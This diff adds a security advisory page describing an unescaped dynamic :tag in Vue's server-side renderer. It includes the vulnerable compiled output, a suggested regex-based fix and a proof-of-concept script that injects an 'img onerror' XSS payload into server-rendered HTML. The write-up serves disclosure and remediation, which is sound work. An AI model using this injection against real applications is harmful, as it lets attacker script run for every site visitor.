@@ -1,0 +1,86 @@
+---
+title: "Unescaped dynamic :tag in Vue SSR TransitionGroup"
+description: "Vue SSR compiler finding: dynamic TransitionGroup :tag is emitted into SSR HTML with no validation or escaping."
+tested: "Vue SSR 3.5.46"
+published: "2026-11-24"
+illustration: "tags"
+shortTitle: "Vue TransitionGroup"
+titleHtml: "Unescaped dynamic <code>:tag</code> in Vue SSR TransitionGroup (compiler-ssr)"
+listTitle: "Unescaped dynamic :tag in Vue SSR TransitionGroup (compiler-ssr)"
+order: 4
+toc:
+  - id: summary
+    label: "Summary"
+  - id: details
+    label: "Details"
+  - id: proof-of-concept
+    label: "Proof of concept"
+  - id: impact
+    label: "Impact"
+---
+
+<section id="summary">
+
+<h2><a href="#summary">Summary</a></h2>
+
+Vue's SSR compiler emits the runtime value of `<transition-group :tag="...">` directly into the element tag position (`<${_ctx.expr}` and `</${_ctx.expr}>`) with no validation or escaping. When that tag comes from untrusted data, the attacker controls whole wrapper elements of the served HTML — e.g. a live `<img onerror>`. Zero-click stored XSS for every visitor, same end state as the splice, but introduced at codegen. High severity (CVSS 7.2).
+
+</section>
+
+<section id="details">
+
+<h2><a href="#details">Details</a></h2>
+
+`<transition-group>` computes the wrapper element at runtime. The SSR compiler generates code that pushes the raw expression between literal angle brackets, with no validation:
+
+File:
+
+```
+packages/compiler-ssr/src/transforms/ssrTransformTransitionGroup.ts
+```
+
+Compiled output for `<transition-group :tag="tag">...</transition-group>`:
+
+```
+_push(`<${ _ctx.tag }${ _ssrRenderAttrs(_attrs) }>...</${ _ctx.tag }>`)
+```
+
+The runtime value is spliced straight into the tag-name position. There is no tag-name shape check and no escaping, because the compiler treats the value as trusted static text. Vue's own test suite pins this as the expected compiled output (`ssrTransitionGroup.spec.ts` asserts the raw `${_ctx.someTag}` splice), so the vulnerable output is also the documented, tested output.
+
+An app feeding non-developer data to `:tag` (e.g. a theme/config-driven list wrapper) therefore serves attacker markup. The browser parses the SSR response with its primary parser, so an injected `<img onerror>` runs on page load with no interaction.
+
+Suggested fix: wrap the dynamic expression in a small runtime helper (e.g. `ssrValidateTag`) that applies the same tag-name shape gate as the fix (`/^[a-zA-Z][a-zA-Z0-9._:-]*$/`), warning and substituting a safe fallback on failure.
+
+Confirmed on 3.5.46; the same code is present on main.
+
+</section>
+
+<section id="proof-of-concept">
+
+<h2><a href="#proof-of-concept">Proof of concept</a></h2>
+
+```
+const { createSSRApp } = require('vue')
+const { renderToString } = require('@vue/server-renderer')
+
+const app = createSSRApp({
+  template: `<transition-group :tag="tag"><div>item</div></transition-group>`,
+  data: () => ({ tag: 'img src=x onerror=alert(1)' }),
+})
+
+renderToString(app).then(html => console.log(html))
+// <img src=x onerror=alert(1)><div>item</div>
+// </img src=x onerror=alert(1)>
+```
+
+The dynamic wrapper tag became a live `<img onerror=alert(1)>` element in the served HTML. It executes on page load in a browser. (Confirm the codegen directly: `require('@vue/compiler-ssr').compile('<transition-group :tag="tag">...</transition-group>')` emits `<${ _ctx.tag }...` verbatim.)
+
+</section>
+
+<section id="impact">
+
+<h2><a href="#impact">Impact</a></h2>
+
+Stored XSS via markup injection (CWE-79). Affects SSR apps using `<transition-group>` with a `:tag` bound to untrusted data (theme, config, or CMS-driven wrapper element). The attacker controls whole elements in the server-rendered HTML sent to every visitor, including live event handlers, executing on page load with no interaction. Same impact as the tag splice, reached through the compiler-emitted splice instead of the runtime vnode walk.
+
+</section>
